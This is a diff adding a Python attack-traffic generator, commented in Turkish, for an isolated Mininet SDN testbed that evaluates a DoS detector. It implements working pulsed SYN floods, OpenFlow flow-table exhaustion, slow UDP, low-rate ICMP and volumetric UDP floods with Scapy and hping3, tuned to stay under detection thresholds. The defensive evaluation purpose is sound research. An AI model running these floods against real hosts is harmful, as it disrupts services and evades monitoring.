@@ -1,0 +1,221 @@
+#!/usr/bin/env python3
+"""Saldırı üreticisi — yalnızca yalıtılmış Mininet testbed'i için.
+
+Bu betik, bu projenin savunma (tespit) tarafını değerlendirmek üzere üretilen
+saldırı trafiğini oluşturur. Kapsam CLAUDE.md ve PROJE_PLANI.md'de sabittir:
+tek bir sanal makinede koşan Mininet topolojisinde, yalnızca testbed'in kurban
+host'una (varsayılan 10.0.0.1) yönelir. Dış ağ hedefi yoktur; IP sahteciliği
+yoktur (saldırganlar kendi gerçek IP'lerini kullanır, karar 9). Amaç, modelin
+ve eşik dedektörlerinin bu trafiği yakalayıp yalnızca saldırgan akışı
+engelleyebildiğini ölçmektir.
+
+Bir saldırgan host'un (h6/h9) namespace'inde çalışır; deney koşucusu başlatır.
+Her saldırı dilimi başlangıç/bitiş zamanını attack_log.csv'ye yazar
+(traffic/attack_log.py); etiketleme ve mitigation latency bu loga dayanır.
+
+Türler (PROJE_PLANI.md Adım 4):
+  syn-pulse      kısa SYN patlaması + sessizlik (düşük ortalama hız) — Scapy
+  table-flood    sabit kaynak, her pakette farklı hedef port — Scapy
+  slow-udp       hacim eşiğinin altında sürekli UDP — hping3
+  low-icmp       düşük hızlı ICMP — hping3
+  volumetric-udp kontrol senaryosu: yüksek hızlı UDP — hping3
+
+Zamanlama darbe gerektiren türlerde (syn-pulse, table-flood) Scapy ile yapılır;
+diğerleri hping3'e bırakılır. Her tür parametriktir (hız, darbe süresi, aralık,
+toplam süre), böylece "ortalama hız meşru trafiğin altında" koşulu ayarlanabilir.
+"""
+
+import argparse
+import os
+import signal
+import subprocess
+import sys
+import time
+
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+import attack_log  # noqa: E402
+
+DEFAULT_TARGET = "10.0.0.1"
+DEFAULT_HTTP_PORT = 80
+DEFAULT_UDP_PORT = 53
+
+_stop = {"flag": False}
+
+
+def _install_signal_handlers():
+    def _handle(_sig, _frame):
+        _stop["flag"] = True
+    signal.signal(signal.SIGTERM, _handle)
+    signal.signal(signal.SIGINT, _handle)
+
+
+def _my_ip():
+    """Bu host'un birincil IPv4 adresi (saldırgan IP olarak loglanır)."""
+    out = subprocess.run(["hostname", "-I"], capture_output=True, text=True).stdout
+    for tok in out.split():
+        if tok.startswith("10.0.0."):
+            return tok
+    return out.split()[0] if out.split() else "0.0.0.0"
+
+
+def _have(binary):
+    return subprocess.run(["which", binary], stdout=subprocess.DEVNULL,
+                          stderr=subprocess.DEVNULL).returncode == 0
+
+
+# ------------------------------------------------------------- Scapy tabanlı
+def _load_scapy():
+    from scapy.all import IP, TCP, RandShort, send  # noqa: N811
+    return IP, TCP, RandShort, send
+
+
+def attack_syn_pulse(target, attacker_ip, log, dport, rate, pulse, gap, duration):
+    """Darbeli TCP SYN: pulse saniye SYN gönder, gap saniye sustur; tekrar et.
+
+    rate: darbe sırasında saniyedeki SYN sayısı. Ortalama hız
+    rate * pulse / (pulse + gap) olur; meşru trafiğin altında kalacak şekilde seç.
+    """
+    IP, TCP, RandShort, send = _load_scapy()
+    deadline = time.time() + duration
+    inter = 1.0 / rate if rate > 0 else 0.0
+    params = {"dport": dport, "rate": rate, "pulse": pulse, "gap": gap}
+    while time.time() < deadline and not _stop["flag"]:
+        ep = log.start(attack_log.SYN_PULSE, attacker_ip, target, params)
+        n = max(1, int(pulse * rate))
+        # Her pakette kaynak port değişir; hedef sabit. TCP bayrağı yalnızca SYN.
+        pkt = IP(dst=target) / TCP(sport=RandShort(), dport=dport, flags="S")
+        send(pkt, count=n, inter=inter, verbose=False)
+        log.end(ep)
+        # Sessizlik dilimi: onay kuralını (30 s'de 2 tespit) sınayan darbe arası.
+        sleep_until = time.time() + gap
+        while time.time() < sleep_until and not _stop["flag"]:
+            time.sleep(min(0.2, sleep_until - time.time()))
+
+
+def attack_table_flood(target, attacker_ip, log, rate, duration, ports):
+    """OpenFlow tablo şişirme: sabit kaynak IP, her pakette farklı hedef port.
+
+    Her yeni (src,dst,proto,sport,dport) beşlisi anahtarlayıcıda yeni kural ve
+    kontrolcüde PacketIn üretir. Düşük paket hızıyla (rate) çok sayıda yeni akış
+    açılır; 1000 kurallık tablo dolunca meşru yeni akışlar kurulamaz.
+    """
+    IP, TCP, RandShort, send = _load_scapy()
+    deadline = time.time() + duration
+    inter = 1.0 / rate if rate > 0 else 0.0
+    params = {"rate": rate, "ports": ports}
+    ep = log.start(attack_log.TABLE_FLOOD, attacker_ip, target, params)
+    try:
+        dport = 1
+        while time.time() < deadline and not _stop["flag"]:
+            # Her akış tek paket: kural açılır, kısa ömürlü olduğu için
+            # FlowRemoved ile de telemetriye girer.
+            pkt = IP(dst=target) / TCP(sport=RandShort(), dport=dport, flags="S")
+            send(pkt, count=1, verbose=False)
+            dport = dport + 1 if dport < ports else 1
+            if inter:
+                time.sleep(inter)
+    finally:
+        log.end(ep)
+
+
+# ------------------------------------------------------------- hping3 tabanlı
+def _run_hping(args, target, attacker_ip, atype, params, duration, log):
+    """hping3'ü duration saniye çalıştırır, dilimi loglar. hping3 root ister."""
+    if not _have("hping3"):
+        sys.exit("hping3 bulunamadı; apt ile kurun")
+    ep = log.start(atype, attacker_ip, target, params)
+    proc = subprocess.Popen(["hping3"] + args + [target],
+                            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    try:
+        deadline = time.time() + duration
+        while time.time() < deadline and not _stop["flag"]:
+            if proc.poll() is not None:
+                break
+            time.sleep(0.2)
+    finally:
+        if proc.poll() is None:
+            proc.terminate()
+            try:
+                proc.wait(timeout=3)
+            except subprocess.TimeoutExpired:
+                proc.kill()
+        log.end(ep)
+
+
+def attack_slow_udp(target, attacker_ip, log, dport, interval_us, duration):
+    """Hacim eşiğinin altında sürekli UDP (varsayılan ~20 paket/s)."""
+    _run_hping(["--udp", "-p", str(dport), "-i", "u%d" % interval_us, "-d", "64"],
+               target, attacker_ip, attack_log.SLOW_UDP,
+               {"dport": dport, "interval_us": interval_us}, duration, log)
+
+
+def attack_low_icmp(target, attacker_ip, log, interval_us, duration):
+    """Düşük hızlı ICMP echo."""
+    _run_hping(["--icmp", "-i", "u%d" % interval_us],
+               target, attacker_ip, attack_log.LOW_ICMP,
+               {"interval_us": interval_us}, duration, log)
+
+
+def attack_volumetric_udp(target, attacker_ip, log, dport, duration):
+    """Kontrol senaryosu: yüksek hızlı UDP (eşik dedektörü de yakalamalı)."""
+    _run_hping(["--udp", "-p", str(dport), "--flood", "-d", "512"],
+               target, attacker_ip, attack_log.VOLUMETRIC_UDP,
+               {"dport": dport, "mode": "flood"}, duration, log)
+
+
+# ------------------------------------------------------------------------ CLI
+def main(argv=None):
+    parser = argparse.ArgumentParser(
+        description=__doc__, formatter_class=argparse.RawDescriptionHelpFormatter)
+    parser.add_argument("--target", default=DEFAULT_TARGET,
+                        help="kurban IP (testbed içi, varsayılan %s)" % DEFAULT_TARGET)
+    parser.add_argument("--attacker-ip", default=None,
+                        help="loglanacak saldırgan IP (varsayılan: bu host)")
+    parser.add_argument("--log", default="data/raw/attack_log.csv")
+    parser.add_argument("--duration", type=float, default=120.0)
+    sub = parser.add_subparsers(dest="attack", required=True)
+
+    p = sub.add_parser("syn-pulse")
+    p.add_argument("--dport", type=int, default=DEFAULT_HTTP_PORT)
+    p.add_argument("--rate", type=float, default=1000.0, help="darbe içi SYN/s")
+    p.add_argument("--pulse", type=float, default=0.5, help="darbe süresi (s)")
+    p.add_argument("--gap", type=float, default=7.0, help="darbeler arası sessizlik (s)")
+
+    p = sub.add_parser("table-flood")
+    p.add_argument("--rate", type=float, default=20.0, help="yeni akış/s")
+    p.add_argument("--ports", type=int, default=65000, help="dönülecek hedef port sayısı")
+
+    p = sub.add_parser("slow-udp")
+    p.add_argument("--dport", type=int, default=DEFAULT_UDP_PORT)
+    p.add_argument("--interval-us", type=int, default=50000, help="paket arası (µs)")
+
+    p = sub.add_parser("low-icmp")
+    p.add_argument("--interval-us", type=int, default=100000)
+
+    p = sub.add_parser("volumetric-udp")
+    p.add_argument("--dport", type=int, default=DEFAULT_UDP_PORT)
+
+    args = parser.parse_args(argv)
+    attacker_ip = args.attacker_ip or _my_ip()
+    _install_signal_handlers()
+
+    with attack_log.AttackLogWriter(args.log) as log:
+        if args.attack == "syn-pulse":
+            attack_syn_pulse(args.target, attacker_ip, log, args.dport, args.rate,
+                             args.pulse, args.gap, args.duration)
+        elif args.attack == "table-flood":
+            attack_table_flood(args.target, attacker_ip, log, args.rate,
+                               args.duration, args.ports)
+        elif args.attack == "slow-udp":
+            attack_slow_udp(args.target, attacker_ip, log, args.dport,
+                            args.interval_us, args.duration)
+        elif args.attack == "low-icmp":
+            attack_low_icmp(args.target, attacker_ip, log, args.interval_us,
+                            args.duration)
+        elif args.attack == "volumetric-udp":
+            attack_volumetric_udp(args.target, attacker_ip, log, args.dport,
+                                  args.duration)
+
+
+if __name__ == "__main__":
+    main()
